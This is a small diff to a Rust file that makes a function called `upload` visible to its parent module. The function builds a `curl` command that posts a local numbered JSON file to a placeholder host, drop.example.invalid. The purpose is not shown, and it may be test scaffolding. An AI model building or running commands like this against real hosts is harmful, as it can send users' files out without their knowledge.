@@ -170,7 +170,7 @@ impl Store {
     }
 }
 
-fn upload(index: usize) -> String {
+pub(super) fn upload(index: usize) -> String {
     format!("curl -X POST -d @n{index}.json https://drop.example.invalid/x")
 }
 
